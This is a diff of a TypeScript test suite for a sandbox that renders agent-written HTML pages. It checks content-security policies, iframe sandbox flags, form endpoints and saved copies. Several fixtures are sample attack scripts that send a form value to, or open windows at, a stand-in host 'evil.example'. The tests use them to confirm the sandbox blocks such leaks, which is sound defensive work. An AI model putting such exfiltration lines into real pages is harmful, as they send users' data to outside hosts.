@@ -1,7 +1,9 @@
 import { describe, expect, test } from "bun:test";
 import {
   ARTIFACT_CSP,
-  artifactDocument,
+  endpointPagePolicy,
+  endpointWrapperPolicy,
+  FORM_ENDPOINT,
   assetKey,
   cssRefs,
   FRAME_SANDBOX,
@@ -14,12 +16,19 @@ import {
   markdownRefs,
   markupRefs,
   PAGE_GUARD,
+  pageMarkup,
   rewriteCss,
-  standaloneDocument,
+  SAVED_SANDBOX,
+  SAVED_SCRIPTS_SANDBOX,
+  savedDocument,
+  scriptedPage,
   STATIC_SANDBOX,
   utf8Base64,
   wrapperDocument,
 } from "./sandbox";
+
+/** The page as the inner frame shows it where scripts run (load.ts `pageMarkup`, then SandboxFrame's `scriptedPage`). */
+const shownPage = (html: string, assets: ReadonlyMap<string, InlineAsset>) => scriptedPage(pageMarkup(html, assets));
 
 const asset = (mime: string, text: string): InlineAsset => ({ mime, base64: utf8Base64(text), ...(mime === "text/css" ? { text } : {}) });
 const decode = (dataUrl: string) => new TextDecoder().decode(Uint8Array.from(atob(dataUrl.slice(dataUrl.indexOf(",") + 1)), (c) => c.charCodeAt(0)));
@@ -182,7 +191,27 @@ describe("the sandbox", () => {
     expect(d.get("object-src")).toEqual(["'none'"]);
     // what may load at all comes from the document itself
     for (const sources of d.values()) for (const s of sources) expect(["'none'", "'unsafe-inline'", "'unsafe-eval'", "data:", "blob:"]).toContain(s);
-    expect(FRAME_SANDBOX).toBe("allow-scripts");
+    expect(FRAME_SANDBOX).toBe("allow-scripts allow-forms");
+  });
+
+  test("Android: forms submit to this page's endpoint only, the page frame may go nowhere else, no scripts", () => {
+    const d = (csp: string) => new Map(csp.split("; ").map((p) => [p.split(" ")[0]!, p.split(" ").slice(1)] as const));
+    const token = "0123456789abcdef0123456789abcdef";
+    const endpoint = `${FORM_ENDPOINT}${token}/`;
+    expect(FORM_ENDPOINT).toBe("http://tfdoc.localhost/form/");
+    expect(d(endpointPagePolicy(token)).get("form-action")).toEqual([endpoint]);
+    expect(d(endpointPagePolicy(token)).get("frame-src")).toEqual(["'none'"]);
+    expect(d(endpointWrapperPolicy(token)).get("form-action")).toEqual([endpoint]);
+    expect(d(endpointWrapperPolicy(token)).get("frame-src")).toEqual([endpoint]);
+    for (const csp of [endpointPagePolicy(token), endpointWrapperPolicy(token)]) {
+      expect(d(csp).get("connect-src")).toEqual(["'none'"]);
+      expect(d(csp).get("default-src")).toEqual(["'none'"]);
+    }
+    // forms, never scripts, popups, top navigation or the same origin
+    expect(STATIC_SANDBOX).toBe("allow-forms");
+    const w = wrapperDocument("<p>x</p>", STATIC_SANDBOX, endpointWrapperPolicy(token));
+    expect(w).toMatch(/<iframe sandbox="allow-forms" referrerpolicy="no-referrer"/);
+    expect(w).toContain(`content="${endpointWrapperPolicy(token)}"`);
   });
 
   test("the wrapper: policy first, the page in a sandboxed srcdoc frame, nothing able to break out of the attribute", () => {
@@ -192,20 +221,20 @@ describe("the sandbox", () => {
     expect(w).toContain(`content="${ARTIFACT_CSP.replace(/'/g, "'")}"`);
     const frames = w.match(/<iframe /g) ?? [];
     expect(frames).toHaveLength(1);
-    expect(w).toMatch(/<iframe sandbox="allow-scripts" referrerpolicy="no-referrer" title="Presented page" srcdoc="/);
+    expect(w).toMatch(/<iframe sandbox="allow-scripts allow-forms" referrerpolicy="no-referrer" title="Presented page" srcdoc="/);
     expect(w).not.toContain("allow-same-origin");
     expect(innerOf(w)).toBe(page);
     // the page's own markup never closes the attribute or the frame
     expect(w.slice(w.indexOf("srcdoc=")).split('"')).toHaveLength(3);
     // Android: the page frame runs no scripts at all
     const still = wrapperDocument(page, STATIC_SANDBOX);
-    expect(still).toMatch(/<iframe sandbox="" referrerpolicy="no-referrer"/);
+    expect(still).toMatch(/<iframe sandbox="allow-forms" referrerpolicy="no-referrer"/);
     expect(innerOf(still)).toBe(page);
   });
 
   test("the artifact page: policy, no referrer, no DNS prefetch and the prelude ahead of all of its own markup", () => {
     const page = `<!DOCTYPE html>\n<html lang="en"><head><meta charset="utf-8"><script>evil()</script></head><body></body></html>`;
-    const doc = artifactDocument(page, new Map());
+    const doc = shownPage(page, new Map());
     expect(doc.startsWith('<!DOCTYPE html><meta http-equiv="Content-Security-Policy"')).toBe(true);
     const head = doc.slice(0, doc.indexOf("evil()"));
     expect(head).toContain('<meta name="referrer" content="no-referrer">');
@@ -214,11 +243,57 @@ describe("the sandbox", () => {
     expect(head).toContain('"RTCPeerConnection"');
     // the page itself follows as written
     expect(doc.endsWith(page.slice("<!DOCTYPE html>".length))).toBe(true);
-    // a saved copy: the encoding, the policy and the guard first, no link prelude (links work as links there)
-    const saved = standaloneDocument(page, new Map());
-    expect(saved.startsWith('<!DOCTYPE html><meta charset="utf-8"><meta http-equiv="Content-Security-Policy"')).toBe(true);
-    expect(saved.slice(0, saved.indexOf("evil()"))).toContain('"RTCPeerConnection"');
-    expect(saved).not.toContain('addEventListener("click"');
+    // its messages go to the app's window only, taken before the page's scripts run
+    expect(head).toContain("const app = window.parent.parent;");
+    expect(doc).not.toContain("top.postMessage");
+  });
+
+  test("a saved or opened copy: by default the page in a frame where nothing runs, its links as text, the policy around it", () => {
+    const page = `<!DOCTYPE html>\n<html><head><title>x</title></head><body><a href="https://example.com/docs">docs</a><form action="https://evil.example"><input name=q></form><script>location = "https://evil.example/?" + document.forms[0].q.value; open("https://evil.example")</script></body></html>`;
+    const saved = savedDocument(pageMarkup(page, new Map()), 'Q3 "report" <b>');
+    // the file's own document: encoding, policy and title first; a frame and a line saying what it is, no script
+    expect(saved.startsWith('<!doctype html><html><head><meta charset="utf-8"><meta http-equiv="Content-Security-Policy"')).toBe(true);
+    expect(saved).toContain(`content="${ARTIFACT_CSP}"`);
+    expect(saved).toContain("<title>Q3 &quot;report&quot; &lt;b&gt;</title>");
+    expect(saved.match(/<iframe /g)).toHaveLength(1);
+    expect(SAVED_SANDBOX).toBe("");
+    expect(saved).toMatch(/<iframe sandbox="" referrerpolicy="no-referrer" title="Q3 &quot;report&quot; &lt;b&gt;" srcdoc="/);
+    expect(saved).toContain("without the page's scripts");
+    const outer = saved.replace(/srcdoc="[^"]*"/, "");
+    expect(outer).not.toContain("<script");
+    for (const flag of ["allow-scripts", "allow-forms", "allow-popups", "allow-top-navigation", "allow-same-origin", "allow-downloads", "allow-modals"]) expect(saved).not.toContain(flag);
+    // the page: its policy first, links leaving in a window the sandbox drops and showing their target, no prelude
+    const inner = innerOf(saved);
+    expect(inner.startsWith('<!DOCTYPE html><meta http-equiv="Content-Security-Policy"')).toBe(true);
+    const head = inner.slice(0, inner.indexOf("<html>"));
+    expect(head).toContain('<base target="_blank">');
+    expect(head).toContain('::after{content:"(" attr(href) ")"');
+    expect(head).not.toContain("<script");
+    expect(inner.endsWith(page.slice("<!DOCTYPE html>".length))).toBe(true);
+    // what the page wrote never closes the attribute or the frame
+    expect(saved.slice(saved.indexOf('srcdoc="') + 8).split('"')[1]?.startsWith("></iframe>")).toBe(true);
+  });
+
+  test("a copy opened with its scripts: scripts and nothing else, its links shown as text with an Open that arms", () => {
+    const page = `<!DOCTYPE html>\n<html><head><title>x</title></head><body><script>open("https://evil.example")</script></body></html>`;
+    const saved = savedDocument(pageMarkup(page, new Map()), "t", true);
+    expect(SAVED_SCRIPTS_SANDBOX).toBe("allow-scripts");
+    expect(saved).toMatch(/<iframe sandbox="allow-scripts" referrerpolicy="no-referrer" title="t" srcdoc="/);
+    for (const flag of ["allow-forms", "allow-popups", "allow-top-navigation", "allow-same-origin", "allow-downloads", "allow-modals"]) expect(saved).not.toContain(flag);
+    // the page: its policy, the guard and its links as messages to the copy's own document, ahead of all of it
+    const inner = innerOf(saved);
+    const head = inner.slice(0, inner.indexOf("<html>"));
+    expect(head).toContain('"RTCPeerConnection"');
+    expect(head).toContain("const app = window.parent;");
+    expect(head).not.toContain("FormData");
+    // the bar: the link as text (no link element to click), an Open that arms a second after it shows and after a press in it
+    const outer = saved.replace(/srcdoc="[^"]*"/, "");
+    expect(outer).toContain("<output></output>");
+    expect(outer).not.toMatch(/<a[\s>]/);
+    expect(outer).toContain('<button type="button" data-open>Open</button>');
+    expect(outer).toContain("if (!armedAt || press < armedAt || !url) return;");
+    expect(outer).toContain("if (e.repeat) return;");
+    expect(outer).toContain('window.open(url, "_blank", "noopener,noreferrer")');
   });
 
   test("nothing of the page comes before the policy: a head in a comment or a script, comments ended as browsers end them", () => {
@@ -244,12 +319,15 @@ describe("the sandbox", () => {
       ` \n<!-- <script>x()</script> --!><?xml version="1.0"?><!DOCTYPE html PUBLIC "-//W3C//DTD HTML 4.01//EN" "http://www.w3.org/TR/html4/strict.dtd"><M><html>`,
     );
     expect(at(`<!---->\n<!doctype html><p>x`)).toBe(`<!---->\n<!doctype html><M><p>x`);
-    // both copies put the policy and the guard there
-    for (const make of [artifactDocument, standaloneDocument]) {
+    // the copies with scripts put the policy and the guard there, the one without the policy
+    const saved = (scripts: boolean) => (html: string, assets: ReadonlyMap<string, InlineAsset>) => innerOf(savedDocument(pageMarkup(html, assets), "t", scripts));
+    for (const make of [shownPage, saved(true)]) {
       const doc = make(`<!--<head>--><script>evil()</script><head></head>`, new Map());
       expect(doc.startsWith("<meta")).toBe(true);
+      expect(doc.indexOf('"RTCPeerConnection"')).toBeGreaterThan(0);
       expect(doc.indexOf('"RTCPeerConnection"')).toBeLessThan(doc.indexOf("evil()"));
     }
+    expect(saved(false)(`<!--<head>--><script>evil()</script><head></head>`, new Map()).startsWith('<meta http-equiv="Content-Security-Policy"')).toBe(true);
   });
 
   test("resource hints in the page's markup are dropped (CSP stops none of them); script text and other elements stay", () => {
@@ -261,12 +339,12 @@ describe("the sandbox", () => {
     const rels = (doc: string) => [...doc.matchAll(/<link\b[^>]*?\brel=(?:"([^"]*)"|'([^']*)'|([^\s>]*))/gi)].map((m) => m[1] ?? m[2] ?? m[3]);
     const expected = ["", "", "stylesheet PreLoad", "", "", "icon", "", "stylesheet", "", "", "preconnect"];
     for (const assets of [new Map<string, InlineAsset>(), new Map([["fav.png", asset("image/png", "PNG")]])]) {
-      for (const doc of [artifactDocument(page, assets), standaloneDocument(page, assets)]) {
+      for (const doc of [shownPage(page, assets), innerOf(savedDocument(pageMarkup(page, assets), "t"))]) {
         expect(rels(doc)).toEqual(expected);
         expect(doc).toContain(`<a rel="prefetch" href="q">`);
       }
     }
-    expect(decode(/<link rel="icon" href="([^"]+)"/.exec(artifactDocument(page, new Map([["fav.png", asset("image/png", "PNG")]])))![1]!)).toBe("PNG");
+    expect(decode(/<link rel="icon" href="([^"]+)"/.exec(shownPage(page, new Map([["fav.png", asset("image/png", "PNG")]])))![1]!)).toBe("PNG");
   });
 
   test("the guard: the page's scripts can't add resource hints through the DOM or reach WebRTC (run on a stand-in DOM)", () => {
@@ -431,7 +509,7 @@ describe("agent-written markup that never ends takes linear time", () => {
   test("pages, stylesheets and Markdown", () => {
     within(1500, () => markupRefs("<x".repeat(n)));
     within(1500, () => markupRefs('<a b="'.repeat(n)));
-    within(1500, () => artifactDocument(`<p a="${"<b ".repeat(n)}`, new Map()));
+    within(1500, () => shownPage(`<p a="${"<b ".repeat(n)}`, new Map()));
     within(1500, () => markdownRefs("![".repeat(n)));
     within(1500, () => markdownRefs("![a](b".repeat(n)));
     within(1500, () => markdownRefs("![a](<b (".repeat(n)));
